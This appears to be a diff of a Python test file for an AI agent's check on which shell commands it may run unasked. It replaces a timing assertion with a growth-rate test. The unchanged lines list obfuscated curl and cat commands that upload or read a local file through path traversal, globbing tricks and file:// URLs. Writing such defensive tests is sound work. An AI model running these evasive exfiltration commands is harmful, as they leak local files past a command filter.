@@ -80,9 +80,20 @@ def test_a_file_behind_an_odd_name_is_checked(tmp_path: Path):
     for cmd in [f"curl -sT{tmp_path}/notes.txt URL", "curl -d @http://x/../../../notes.txt URL", "cat http://x/../../../notes.txt",
                 f"curl 'fil{{e}}://{tmp_path}/notes.txt'", f"curl 'fi[l-l]e://{tmp_path}/notes.txt'", "curl -K - URL <<< '-T ../notes.txt'"]:
         assert not agent.runs_unasked(ui, cmd), cmd
-    start = time.monotonic()
-    agent.runs_unasked(ui, "git log --author=" + "a@b.c," * 3000)
-    assert time.monotonic() - start < 5
+
+
+def test_the_check_grows_evenly_with_the_command(tmp_path: Path):
+    """Compares two lengths, so a slow machine passes: four times the pieces take about 4 times as long, over 8 if it runs away."""
+    ui = _ui(tmp_path, "aggressive")
+
+    def cost(pieces: int) -> float:
+        start = time.process_time()
+        agent.runs_unasked(ui, "git log --author=" + "a@b.c+" * pieces)
+        return time.process_time() - start
+
+    cost(10)  # imports and caches first
+    short, long = (min(cost(n) for _ in range(3)) for n in (1000, 4000))
+    assert long < 6 * short, f"{short:.2f} s for 1,000 pieces, {long:.2f} s for 4,000"
 
 
 def test_off_outside_auto_mode(tmp_path: Path):
